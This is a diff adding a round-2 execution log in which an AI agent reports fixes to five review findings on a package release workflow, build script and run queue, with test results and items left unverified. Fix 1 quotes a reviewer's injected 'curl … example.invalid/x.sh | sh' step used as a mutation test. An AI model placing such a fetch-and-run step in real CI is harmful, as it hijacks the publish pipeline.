@@ -3067,3 +3067,23 @@ items in the README. S4 not started.
 **Attacks tried:** a hidden command in the OIDC job (found 1); error re-delivery from the run queue (nit 2); leaking an internal type through the façade (caught); a deep import into `dist/` (caught by the consumer); tarball contents/secret grep (clean); goldens/broker drift (none).
 
 **Executor behaviour:** faithful to the plan, drifts declared with reasons, honest about what was not run (CI, bench, live). One test weaker than its title claims.
+
+## Execution — S3 round 2
+
+*— claude-opus-5-5, 2026-12-27 — answers «## Review — S3» (REQUEST-CHANGES). All five findings fixed; none rebutted. Nothing published.*
+
+| # | Fix | Red first → green |
+|---|---|---|
+| 1 | `scripts/test/devkit-release-workflow.test.ts` (publish test, `:99`): the `publish` job's steps must EQUAL, in order, `setup-node → the verbatim version assert (`PUBLISH_VERSION_ASSERT`) → download-artifact → `echo "$SHA256  $TARBALL" \| sha256sum -c` → `npm publish "./$TARBALL" --access public --ignore-scripts``; every step `env` value is `${{ needs.build.outputs.(sha256\|tarball) }}`. | The reviewer's X9 (`curl -s https://example.invalid/x.sh \| sh; npm --version` step in `publish`) on the OLD test: `9 pass · 0 fail` (reproduced). On the new test: `(fail) … its steps are EXACTLY …`, `8 pass · 1 fail`. Order mutation (publish before the sha check): same test red. Workflow file unchanged. |
+| 2 | `packages/kernel/src/devkit/run.ts:247` — `RunQueue.fail` keeps `failure` only when no reader was waiting, so the error reaches the reader once. | New `devkit-run.test.ts` case «a reader waiting when the run fails gets the error once, then done»: red on the old queue (the 2nd `next()` rejected again with `ModelRequestError … status 400`), green after. |
+| 3 | `.github/workflows/devkit.yml` path filters (push + pull_request) add `package.json`, `tsconfig.json`, `LICENSE`, `NOTICE`. | New test «its path filter covers everything that shapes the package» (exact sorted list): red before the edit (`9 pass · 1 fail`), green after. |
+| 4 | `scripts/devkit-build.ts:141` — two tsc passes: JS with `--removeComments --declaration false`, then `--emitDeclarationOnly` (the `.d.ts` keep their JSDoc for editors). The build now FAILS on any `docs/(feat\|fix\|eval)/` left in a shipped `.js`. | That check on the old one-pass build: `error: …/dist/image-labels.js: an internal docs/ reference survived the build`; after: 0 `.js` files with such a reference (24 `.d.ts` keep JSDoc, by choice). |
+| 5 | `packages/kernel/README.md` (Tools): `approve` gets no signal; one that never settles keeps the run and `run.result` waiting after a cancel or `break` — give it its own timeout. | Docs only. |
+
+**Re-measured package** (`bun run devkit:pack`): `OK — 72 files, 264960 B unpacked` (was 337 699 B: the JS lost its comments); the cap is re-set to measured + 25% = `331_000` (`scripts/devkit-pack.ts`). `npm pack --dry-run`: package size 73.9 kB, unpacked 265.0 kB, shasum `8b9baf2be316425af79bc74aa17b662501030688`, 72 files, the same file list (`pack-files.txt` unchanged).
+
+**The compiled package again, locally** (new tarball, copy of `consumer/` in `.tentacle/tmp/`): `devkit journey OK` on node v20.20.2, v25.0.0, bun 1.4.5, workerd; `tsc` node16 + bundler rc 0 (TS 5.7.2).
+
+**Gate:** `bun run check` → `30979 pass · 29 skip · 0 fail` (2181 files), typecheck clean, lint 0/0.
+
+**Still open (unchanged, not this round's):** the GitHub CI runs (no push), the harness bench vs `main` before the merge (REQUIRED, the orchestrator's), npm environment enforcement (UNVERIFIED). The owner's first-publish steps in «Execution — S3» stand.
